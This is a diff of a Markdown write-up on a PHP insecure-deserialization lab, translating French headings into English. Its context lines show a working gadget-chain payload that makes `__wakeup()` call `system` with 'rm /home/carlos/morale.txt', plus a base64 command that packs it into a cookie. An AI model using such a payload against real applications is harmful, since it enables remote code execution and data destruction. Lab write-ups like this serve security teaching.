@@ -122,7 +122,7 @@ class DefaultMap {
 * Pendant `unserialize()`, PHP appelle automatiquement `__wakeup()`.
 * Ici, `__wakeup()` appelle `build_product()`.
 
-#### Propagation Vers `Product`
+#### Propagation to `Product`
 
 `build_product()` fait :
 
@@ -177,7 +177,7 @@ O:14:"CustomTemplate":2:{s:17:"default_desc_type";s:26:"rm /home/carlos/morale.t
 
 #### Base64 Encoding for Cookie
 
-Commande :
+Command:
 
 ```bash
 echo 'O:14:"CustomTemplate":2:{s:17:"default_desc_type";s:26:"rm /home/carlos/morale.txt";s:4:"desc";O:10:"DefaultMap":1:{s:8:"callback";s:6:"system";}}' | base64 -w 0 ; echo
